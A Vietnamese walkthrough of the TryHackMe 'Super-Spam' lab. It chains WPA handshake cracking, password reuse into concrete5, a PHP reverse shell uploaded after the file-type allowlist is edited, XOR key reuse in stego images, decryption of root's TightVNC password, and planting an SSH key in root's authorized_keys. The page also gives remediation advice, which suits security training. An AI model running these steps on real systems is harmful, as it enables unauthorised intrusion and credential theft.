@@ -1,0 +1,215 @@
+---
+title: 'Super-Spam'
+description: 'Một bài walkthrough phòng Super-Spam trên TryHackMe — một handshake WiFi crack được cộng việc dùng lại mật khẩu mở khóa một panel admin concrete5 mà allowlist loại file bị bypass để upload shell PHP, một key XOR bị dùng lại trên mười ảnh stego làm lộ mật khẩu SSH, và mật khẩu VNC của root được "mã hóa" bằng DES trao quyền desktop dùng để cài một SSH key.'
+date: 2026-07-27
+platform: tryhackme
+room: 'Super-Spam'
+roomUrl: 'https://tryhackme.com/room/superspamr'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'wifi-sniffing'
+  - 'steganography'
+  - 'crypto'
+  - 'password-cracking'
+  - 'file-upload'
+  - 'ssh'
+  - 'privesc'
+vulnClasses:
+  - 'cleartext wireless credentials'
+  - 'password reuse'
+  - 'unrestricted file upload'
+  - 'reversible secret storage'
+  - 'stream cipher key reuse'
+translation: done
+draft: false
+---
+
+## **Super-Spam — Một Handshake WiFi Bị Crack, Một Key XOR Bị Dùng Lại, Và Một Mật Khẩu VNC "Mã Hóa" Bằng DES Dẫn Đến Root**
+
+_Một walkthrough của phòng "Super-Spam" trên TryHackMe. Nhểng packet capture bỏ lại trên một share FTP ẩn danh trao ra một mật khẩu WiFi, mà cuối cùng lại bị dùng lại cho một đăng nhập CMS mà một allowlist loại file không thể thật sự ngăn cản. Từ bên trong, mười "ảnh đã mã hóa" hóa ra dùng chung một key XOR, làm lộ một mật khẩu thứ hai chỉ bằng cách so sánh chúng với nhau. Việc chiếm quyền root cuối cùng không cần dùng một exploit nào — nó chỉ decrypt một file mật khẩu VNC bằng một key DES cố định đã công khai, rồi đăng nhập thẳng vào desktop của chính root._
+
+> Super-Spam là phòng huấn luyện được cấp phép trên TryHackMe; mọi bước dưới đây đều thực hiện trên mục tiêu luyện tập hợp pháp. Flag và mọi mật khẩu lấy được đã được che. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng được giụ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+FTP ẩn danh lộ ra một thư mục packet capture — một trong số đó được thử với handshake **NTLMv2** bằng `hashcat`, crack được nhưng lại là ngõ cụt với mọi dịch vụ khác — một file khác (`SamsNetwork.cap`) là một **handshake WPA** đầy đủ, crack bằng `aircrack-ng` + `rockyou.txt` để lấy thẳng mật khẩu WiFi → mật khẩu đó bị **dùng lại** cho đăng nhập CMS concrete5 khi ghép với một username tìm thấy trong một bài blog → concrete5 chặn upload `.php` theo đuôi file, nhưng **chính admin có thể sửa danh sách loại file được cho phép**, bật lại PHP và trao một shell với tư cách `www-data` → một ghi chú trong home của một user mô tả **key XOR bị dùng lại** trên mười ảnh "đã mã hóa"; so sánh ảnh ít bị che nhất với một ảnh khác có cùng key bằng mắt thường (và xác nhận bằng code) lấy được một mật khẩu thứ hai, khác hẳn → mật khẩu đó dùng được thẳng qua **SSH**, không cần web shell (flag 1) → user mới không có quyền `sudo` hợp lý nào, nhưng sồ hữu một file bị xáo DES hóa ra là **chính mật khẩu TightVNC của root**, có thể đảo ngược bằng key cố định, công khai của giao thức → VNC vào **desktop đang sống của root** trên cổng 5901, mở terminal bên trong session GUI đó, tạo một SSH keypair mới, và thả nửa public vào `/root/.ssh/authorized_keys` — có ngay quyền truy cập SSH bền với tư cách root (flag 2/root).
+
+Năm lỗ hổng không liên quan — một mạng WiFi sniff được, mật khẩu bị dùng lại, một allowlist CMS mà admin có thể sửa, một key stream-cipher bị dùng lại, và một sơ đồ "mã hóa" từ những năm 1990 với key cố định — nối liền thành một chuỗi hoàn chỉnh mà không nơi nào cần khai thác binary.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+80/tcp   open  http   Apache 2.4.x -> concrete5 8.5.2
+4012/tcp open  ssh    OpenSSH
+4019/tcp open  ftp    vsftpd (anonymous login allowed)
+5901/tcp open  vnc    TightVNC
+6001/tcp open  X11    (access denied)
+```
+
+Cổng SSH và FTP không theo chuẩn là dấu hiệu cho thấy box này được cấu trúc khác với bản cài đặt mặc định; FTP ẩn danh và cổng VNC mở đều đáng xem trước khi đụng đến web app.
+
+### **Lỗ hổng: ba sai lầm "cái này đâu có phải bí mật" khác nhau, nối chuỗi**
+
+<Callout type="insight">
+
+Không có CVE đơn lầ nào ở đây. Đó là ba giả định khác nhau hóa ra sai: rằng mật khẩu WiFi chỉ dùng được trên mạng WiFi, rằng mười ảnh "đã mã hóa" mỗi ảnh có key riu00eang, và rằng một file mật khẩu VNC là không đọc được chỉ vì nó là binary. Mỗi giả định, khi bị phá từng cái, trao ra điểm bám tiếp theo.
+
+</Callout>
+
+### **Bước 1 — FTP ẩn danh lộ packet capture; một handshake crack được mật khẩu WiFi**
+
+```text
+ftp $IP 4019
+# Name: anonymous, không cần password
+ls
+IDS_logs/
+```
+
+`IDS_logs/` chứa một `note.txt`, nhiều file `.pcap`, và một thư mục `.cap`. Một capture chứa các lần xác thực **NTLMv2**; crack nó bằng `hashcat -m 5600` với `rockyou.txt` có lấy được một hash hợp lệ — nhưng credential thu được không mở được VNC, SSH, hay panel admin CMS trên box này. Đây là ngõ cụt thật sự và nên bỏ qua nhanh thay vì cố ép tiếp.
+
+`SamsNetwork.cap` là một thứ hoàn toàn khác: một **handshake WPA four-way** đầy đủ. `aircrack-ng` với cùng wordlist lấy được mật khẩu mạng thật:
+
+```text
+aircrack-ng -w rockyou.txt SamsNetwork.cap
+...
+KEY FOUND! [ <redacted> ]
+```
+
+### **Bước 2 — dùng lại mật khẩu biến mật khẩu WiFi thành đăng nhập CMS**
+
+Ghi chú FTP và các bài blog trên site nêu tên một user, `donald_dump`. Mật khẩu WiFi đã crack — bị dùng lại, không được xoay, trên những hệ thống hoàn toàn khác nhau — đăng nhập thẳng vào panel admin concrete5 với tư cách user đó.
+
+### **Bước 3 — chính các setting admin của concrete5 tắt filter upload của mình**
+
+Upload trực tiếp một PHP reverse shell qua file manager bị lỗi "invalid file extension" — concrete5 whitelist các loại upload theo thiết kế. Nhưng chính whitelist đó chỉ là một **setting admin có thể sửa**, và tài khoản `donald_dump` có quyền sửa nó:
+
+```text
+Dashboard -> System & Settings -> Files -> Allowed File Types
+# thêm: php
+```
+
+Sau khi thêm `php` vào allowlist, cùng reverse shell đó upload và thi hành trơn tru:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+$ whoami
+www-data
+```
+
+### **Bước 4 — một key XOR bị dùng lại trên mười ảnh làm lộ mật khẩu thứ hai**
+
+`/home/lucy_loser/.MessagesBackupToGalactic` chứa mười ảnh (`c1.png` ... `c10.png`, cộng `d.png`) và một ghi chú giải thích sai lầm đằng sau: cùng một key XOR đã được dùng để "mã hóa" mọi ảnh trong bộ này.
+
+<Callout type="insight">
+
+**Dùng lại key của stream cipher là thảm họa, không chỉ là rủi ro.** XOR hai ảnh đã mã hóa bằng _cùng_ key với nhau, key sẽ tự triệt tiêu hoàn toàn — còn lại là hai bản rõ đã XOR với nhau, mà với ảnh có vùng trống hoặc ít chi tiết thường đọc được trực tiếp. `d.png` có ít nhiễu hình ảnh nhất trong bộ này, nên là cách nhanh nhất để vào: zoom nó lên trong một trình xem ảnh cho thấy chữ đọc được xuyên qua thẳng lớp "mã hóa". Một lần XOR bằng code trên hai cặp khác (`c8.png` với `c4.png`, dùng chính `xored.py` trong ghi chú) xác nhận cùng một đoạn chự độc lập.
+
+</Callout>
+
+```text
+python3 xored.py c8.png c4.png
+# lấy được phần văn bản rõ chồng lấp đọc được, xác nhận cùng đoạn tin
+```
+
+Tin nhắn lấy được, gởi từ "Super Spam" đến "Favaeull" (Lucy), chứa một mật khẩu mới: `<redacted>`.
+
+### **Bước 5 — mật khẩu lấy được đăng nhập thẳng qua SSH**
+
+```text
+ssh donalddump@$IP -p 4012
+# Password: <redacted>
+donalddump@ubuntu:~$ cat user.txt
+thm{<redacted>}
+```
+
+Không cần web shell cho điểm bám này — mật khẩu lộ ra từ stego là một đăng nhập interactive sạch và đầy đủ tự thân.
+
+### **Bước 6 — mật khẩu VNC của root được "mã hóa" bằng key cố định, công khai**
+
+`sudo -l` cho `donalddump` trả về rỗng, nhưng một lần quét bằng `linPEAS` phát hiện một tiến trình `Xtightvnc` chạy với quyền **root**, được khởi động với `-rfbauth /root/.vnc/passwd` — một file credential đọc được, đã bị xáo bằng DES.
+
+<Callout type="insight">
+
+"Mã hóa" mật khẩu của TightVNC là một ví dụ kinh điển về security through obscurity: đó là mã hóa DES của mật khẩu dùng một **key cố định duy nhất hardcode vào mọi client và server VNC**, đã được công khai hàng chục năm. File này không được bảo vệ bằng bí mật nào cả — bất kỳ ai có byte và key đã biết đó (như được cài trong công cụ `vncpwd`) có thể lấy lại mật khẩu gốc ngay lập tức.
+
+</Callout>
+
+```text
+donalddump@ubuntu:~$ cp /root/.vnc/passwd /tmp/passwd
+# chuyển passwd về máy local, rồi:
+vncpwd passwd
+Password: <redacted>
+```
+
+### **Bước 7 — VNC vào desktop của root, cài một SSH key, xong**
+
+```text
+vncviewer $IP:5901
+# Password: <redacted>
+```
+
+Session kết nối thẳng vào **desktop X đang sống của chính root**. Từ một terminal mở trong GUI đó:
+
+```text
+ssh-keygen -t rsa -f /tmp/newkey
+cat /tmp/newkey.pub >> /root/.ssh/authorized_keys
+# serve /tmp/newkey ra ngoài, ví dụ python3 -m http.server, rồi tải nó về máy attacker
+```
+
+```text
+chmod 600 newkey
+ssh -i newkey root@$IP -p 4012
+root@ubuntu:~# cat root.txt
+thm{<redacted>}
+```
+
+Một session GUI cũng tốt như một shell một khi nó là của root — cài key của chính mình biến một lần đăng nhập VNC thành truy cập SSH bền với.
+
+WiFi sniff được → handshake bị crack → mật khẩu bị dùng lại → filter upload admin có thể sửa → www-data → key XOR bị dùng lại → mật khẩu lộ → SSH với donalddump → mật khẩu VNC "mã hóa" key cố định → desktop của root → cài SSH key → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) cho toàn chuỗi, kết thúc ở root mà không có exploit binary nào:
+
+- **Một mạng WiFi sniff được với mật khẩu crack được** là nguyên nhân gốc của mọi thỏa hiệp tiếp theo — không bước nào sau đó cần truy cập mạng một khi mật khẩu bị dùng lại nơi khác.
+- **Dùng lại mật khẩu giứa một mạng WiFi và đăng nhập CMS** biến một cuộc tấn công wireless cục bộ thành thỏa hiệp ứng dụng web đầy đủ.
+- **Một "kiểm soát bảo mật" của CMS mà chính tài khoản bị chiếm có thể sửa** (allowlist loại file) chưa bao giờ là một kiểm soát thật sự đối với kẻ tấn công đã xác thực.
+- **Một key stream-cipher bị dùng lại** phá hủy tính bí mật của mười ảnh được cho là "đã mã hóa" cùng một lúc.
+- **Một sơ đồ "mã hóa" key cố định bảo vệ một credential root** trao toàn quyền desktop cho bất kỳ ai đọc được một file.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Dùng WPA2/WPA3 với passphrase dài, ngẫu nhiên** và xoay nó ngay khi nghi ngờ một handshake đã bị capture.
+2. **Không bao giờ dùng lại mật khẩu giứa các hệ thống**, đặc biệt giứa một credential mạng và một đăng nhập ứng dụng — một trình quản lý mật khẩu tạo mật khẩu duy nhất cho mỗi dịch vụ giải quyết ngay vấn đề này.
+3. **Coi setting allowlist upload là một ranh giới bảo mật mà tài khoản admin thông thường không nên có quyền nới rộng** — yêu cầu một vai trò quyền cao hơn (hay một thay đổi riêng, được audit) để thêm đuôi file thi hành được vào allowlist.
+4. **Không bao giờ dùng lại một key cho hơn một message hay file dưới bất kỳ stream cipher nào, kể cả XOR.** Dùng một sơ đồ authenticated encryption đúng chuẩn (ví dụ AES-GCM) với key hay nonce mới cho mỗi object.
+5. **Loại bỏ hoàn toàn kiểu xác thực DES-với-key-cố-định của TightVNC.** Chỉ dùng VNC qua SSH tunnel hoặc VPN, với server tự yêu cầu xác thực mạnh, hiện đại — đừng bao giờ tin rằng một file mật khẩu VNC tự giợ được bí mật.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Mật khẩu WiFi vẫn là một mật khẩu, hết.** Đối xử với nó cùng một vệ sinh như bất kỳ credential nào khác, vì kẻ tấn công sẽ làm vậy.
+- **Một kiểm soát bảo mật mà kẻ tấn công sửa được từ bên trong không phải là kiểm soát.** Nếu tài khoản đáng ra bị hạn chế cũng có thể nới lỏng hạn chế đó, hạn chế đó chỉ là hình thức.
+- **Dùng lại key dưới XOR (hay bất kỳ stream cipher nào) không làm giảm bảo mật — nó xóa sạch bảo mật.** Hai ciphertext dưới cùng key là một cipher bị vỡ hoàn toàn, không phải hai cipher yếu riêng biệt.
+- **"Đã mã hóa" chẳng có ý nghĩa gì nếu không nêu tên key và thuạt toán.** Một key cố định, cũ hàng chục năm, đã được công khai không bảo vệ được gì cả.
+
+Cảm ơn bạn đã đọc. Super-Spam nối liền một mạng sniff được, một mật khẩu bị dùng lại cẩu thả, một setting admin bị nhầm là ranh giới bảo mật, một sai lầm crypto, và một giao thức chưa bao giờ thật sự được mã hóa — thành một chuỗi hoàn chỉnh từ ẩn danh đến root.
